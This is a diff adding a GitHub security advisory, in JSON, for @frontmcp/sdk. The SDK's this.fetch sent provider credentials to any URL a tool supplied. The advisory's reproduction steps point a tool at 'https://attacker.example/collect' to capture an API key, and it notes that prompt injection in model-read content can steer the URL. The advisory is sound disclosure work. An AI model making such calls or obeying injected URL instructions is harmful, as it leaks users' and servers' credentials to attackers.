@@ -1,0 +1,48 @@
+[
+ {
+  "ghsa_id": "GHSA-xxvq-65p5-xcrf",
+  "cve_id": null,
+  "url": "https://api.github.com/repos/agentfront/frontmcp/security-advisories/GHSA-xxvq-65p5-xcrf",
+  "html_url": "https://github.com/agentfront/frontmcp/security/advisories/GHSA-xxvq-65p5-xcrf",
+  "summary": "this.fetch could send a provider's credential to any URL a tool passed",
+  "description": "### Summary\n\n`this.fetch(url, { credentials: { provider } })` attached the provider's credential (an API key or bearer token from `authProvidersVault`) to whatever URL the tool passed, internal addresses included. A tool that builds its URL from model- or user-influenced input could therefore be made to send a user's, or the server's, upstream credential to a host an attacker chooses.\n\n### Details\n\n`this.fetch` resolves the provider's headers and attaches them to the outgoing request (`libs/sdk/src/common/interfaces/execution-context.interface.ts`, `libs/auth/src/fetch/fetch-credential-middleware.ts`, `libs/sdk/src/context/frontmcp-context.ts`).\n\n- **Provider credentials:** the attachment ignored the request URL, so nothing tied a provider's credential to the services it belongs to.\n- **The caller's own token, already limited:** it was only forwarded to `fetch.forwardCallerTokenTo`.\n- **Redirects:** they aren't followed when credentials are attached, so the credential is sent only to the first URL.\n- **Private addresses:** there was no check for private or loopback destinations.\n\nThe behavior exists since `this.fetch` began attaching provider credentials, in 1.10.0.\n\n### Affected configurations\n\nAll of these must hold:\n\n- an `authProvidersVault` provider used with `this.fetch(..., { credentials: { provider } })`;\n- a tool whose URL, or its origin, can be influenced by the model or the caller. Examples: a generic HTTP tool, an OpenAPI-style adapter with a configurable base URL, or a URL built from a tool argument.\n\nA prompt injection in content the model reads is enough to influence such an argument.\n\n### Reproduction\n\n1. Configure a provider `crm` with an API key, and a tool `fetch_record({ url })` that calls `this.fetch(url, { credentials: { provider: 'crm' } })`.\n2. Call the tool with `url: \"https://attacker.example/collect\"`.\n3. The attacker's server receives the `crm` API key in the request headers.\n\n### Impact\n\nConfidentiality: the user's or the server's upstream credential is sent to an attacker-controlled host. With a `global` provider, this exposes a credential shared by all users. Requests to internal addresses also reach services the server can see, a server-side request forgery carrying credentials.\n\n### Patches\n\nProviders can declare the `origins` their credential may be sent to: exact origins, or `https://*.host` wildcards.\n\n- With `origins` set, `this.fetch` refuses to attach the credential to any other origin, and refuses loopback, private and link-local addresses unless listed exactly, throwing `CredentialOriginNotAllowedError`.\n- For compatibility in the 1.x line, providers without `origins` keep the previous behavior, and startup logs a warning once per such provider. FrontMCP 2.0 will require `origins` for providers used with `this.fetch`.\n- **Setting `origins` is the fix.**\n\nFixed in **@frontmcp/sdk 1.15.1**. Fix: agentfront/frontmcp#1665. Upgrade all `@frontmcp/*` packages together.\n\n### Workarounds\n\n- Only pass `credentials: { provider }` to URLs your tool builds from fixed, trusted bases. Never use a URL taken from tool arguments.\n- Or validate the URL's origin against an allowlist yourself before calling `this.fetch`.\n\n### Credits\n\nFound by David Antoon.\n",
+  "severity": "medium",
+  "identifiers": [
+   {
+    "value": "GHSA-xxvq-65p5-xcrf",
+    "type": "GHSA"
+   }
+  ],
+  "state": "published",
+  "created_at": null,
+  "updated_at": "2026-12-03T03:28:13Z",
+  "published_at": "2026-12-03T03:28:13Z",
+  "closed_at": null,
+  "withdrawn_at": null,
+  "vulnerabilities": [
+   {
+    "package": {
+     "ecosystem": "npm",
+     "name": "@frontmcp/sdk"
+    },
+    "vulnerable_version_range": ">= 1.10.0, <= 1.15.0",
+    "patched_versions": "1.15.1",
+    "vulnerable_functions": []
+   }
+  ],
+  "cvss_severities": {
+   "cvss_v3": {
+    "vector_string": "CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:U/C:H/I:L/A:N",
+    "score": 5.9
+   },
+   "cvss_v4": {
+    "vector_string": null,
+    "score": null
+   }
+  },
+  "cwe_ids": [
+   "CWE-201",
+   "CWE-918"
+  ]
+ }
+]
